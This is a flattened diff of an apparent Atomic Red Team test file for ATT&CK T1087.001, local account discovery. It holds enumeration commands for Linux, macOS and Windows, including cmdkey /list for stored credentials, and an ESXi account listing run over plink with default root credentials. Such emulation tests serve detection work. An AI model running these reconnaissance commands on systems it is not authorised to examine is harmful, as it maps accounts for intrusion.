+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"dependencies",0,"description"],"type":"String","value":"Check if lastlog command exists on the machine\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"dependencies",0,"prereq_command"],"type":"String","value":"if [ -x \"$(command -v lastlog)\" ]; then exit 0; else exit 1; fi\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",4,"dependencies",0,"get_prereq_command"],"type":"String","value":"sudo apt-get install login; exit 1;\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",5],"type":"Hashtable","value":5}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",5,"description"],"type":"String","value":"Utilize groups and id to enumerate users and groups\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",5,"name"],"type":"String","value":"Enumerate users and groups"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",5,"auto_generated_guid"],"type":"String","value":"e6f36545-dc1e-47f0-9f48-7f730f54a02e"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",5,"executor"],"type":"Hashtable","value":2}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",5,"executor","command"],"type":"String","value":"groups\nid\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",5,"executor","name"],"type":"String","value":"sh"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",5,"supported_platforms"],"type":"List`1","value":2}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",5,"supported_platforms",0],"type":"String","value":"linux"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",5,"supported_platforms",1],"type":"String","value":"macos"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",6],"type":"Hashtable","value":5}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",6,"description"],"type":"String","value":"Utilize local utilities to enumerate users and groups\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",6,"name"],"type":"String","value":"Enumerate users and groups"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",6,"auto_generated_guid"],"type":"String","value":"319e9f6c-7a9e-432e-8c62-9385c803b6f2"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",6,"executor"],"type":"Hashtable","value":2}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",6,"executor","command"],"type":"String","value":"dscl . list /Groups\ndscl . list /Users\ndscl . list /Users | grep -v '_'\ndscacheutil -q group\ndscacheutil -q user\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",6,"executor","name"],"type":"String","value":"sh"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",6,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",6,"supported_platforms",0],"type":"String","value":"macos"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",7],"type":"Hashtable","value":5}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",7,"description"],"type":"String","value":"Enumerate all accounts\nUpon execution, multiple enumeration commands will be run and their output displayed in the PowerShell session\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",7,"name"],"type":"String","value":"Enumerate all accounts on Windows (Local)"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",7,"auto_generated_guid"],"type":"String","value":"80887bec-5a9b-4efc-a81d-f83eb2eb32ab"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",7,"executor"],"type":"Hashtable","value":2}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",7,"executor","command"],"type":"String","value":"net user\ndir c:\\Users\\\ncmdkey.exe /list\nnet localgroup \"Users\"\nnet localgroup\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",7,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",7,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",7,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",8],"type":"Hashtable","value":5}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",8,"description"],"type":"String","value":"Enumerate all accounts via PowerShell. Upon execution, lots of user account and group information will be displayed.\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",8,"name"],"type":"String","value":"Enumerate all accounts via PowerShell (Local)"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",8,"auto_generated_guid"],"type":"String","value":"ae4b6361-b5f8-46cb-a3f9-9cf108ccfe7b"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",8,"executor"],"type":"Hashtable","value":2}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",8,"executor","command"],"type":"String","value":"net user\nget-localuser\nget-localgroupmember -group Users\ncmdkey.exe /list\nls C:/Users\nget-childitem C:\\Users\\\ndir C:\\Users\\\nget-localgroup\nnet localgroup\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",8,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",8,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",8,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",9],"type":"Hashtable","value":5}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",9,"description"],"type":"String","value":"Enumerate logged on users. Upon execution, logged on users will be displayed.\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",9,"name"],"type":"String","value":"Enumerate logged on users via CMD (Local)"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",9,"auto_generated_guid"],"type":"String","value":"a138085e-bfe5-46ba-a242-74a6fb884af3"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",9,"executor"],"type":"Hashtable","value":2}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",9,"executor","command"],"type":"String","value":"query user\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",9,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",9,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",9,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10],"type":"Hashtable","value":8}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"executor"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"executor","command"],"type":"String","value":"echo \"\" | \"#{plink_file}\" -batch \"#{vm_host}\" -ssh -l #{vm_user} -pw \"#{vm_pass}\" \"esxcli system account list\"\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"executor","name"],"type":"String","value":"command_prompt"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"executor","elevation_required"],"type":"Boolean","value":false}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"name"],"type":"String","value":"ESXi - Local Account Discovery via ESXCLI"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments"],"type":"Hashtable","value":4}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_user"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_user","description"],"type":"String","value":"Specify the privilege user account on the ESXi server."}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_user","type"],"type":"String","value":"string"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_user","default"],"type":"String","value":"root"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","plink_file"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","plink_file","description"],"type":"String","value":"Path to Plink"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","plink_file","type"],"type":"String","value":"path"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","plink_file","default"],"type":"String","value":"PathToAtomicsFolder\\..\\ExternalPayloads\\plink.exe"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_host"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_host","description"],"type":"String","value":"Specify the host name or IP of the ESXi server."}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_host","type"],"type":"String","value":"string"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_host","default"],"type":"String","value":"atomic.local"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_pass"],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_pass","description"],"type":"String","value":"Specify the privileged user's password."}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_pass","type"],"type":"String","value":"string"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"input_arguments","vm_pass","default"],"type":"String","value":"password"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"description"],"type":"String","value":"An adversary can use ESXCLI to enumerate a list of all local accounts on an ESXi host.\n[Reference](https://lolesxi-project.github.io/LOLESXi/lolesxi/Binaries/esxcli/#account%20enumeration)\"\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"dependency_executor_name"],"type":"String","value":"powershell"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"auto_generated_guid"],"type":"String","value":"9762ac6e-aa60-4449-a2f0-cbbd0e1fd22c"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"dependencies"],"type":"List`1","value":1}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"dependencies",0],"type":"Hashtable","value":3}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"dependencies",0,"description"],"type":"String","value":"Check if we have plink\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"dependencies",0,"prereq_command"],"type":"String","value":"if (Test-Path \"#{plink_file}\") {exit 0} else {exit 1}\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["atomic_tests",10,"dependencies",0,"get_prereq_command"],"type":"String","value":"New-Item -Type Directory \"PathToAtomicsFolder\\..\\ExternalPayloads\\\" -ErrorAction Ignore -Force | Out-Null\nInvoke-WebRequest \"https://the.earth.li/~sgtatham/putty/latest/w64/plink.exe\" -OutFile \"#{plink_file}\" -UseBasicParsing\n"}
+{"sha256":"19ed67c896923e99e03f5ed824d71e680f03134f8e66b3e7eed513ca1261432c","at":["attack_technique"],"type":"String","value":"T1087.001"}
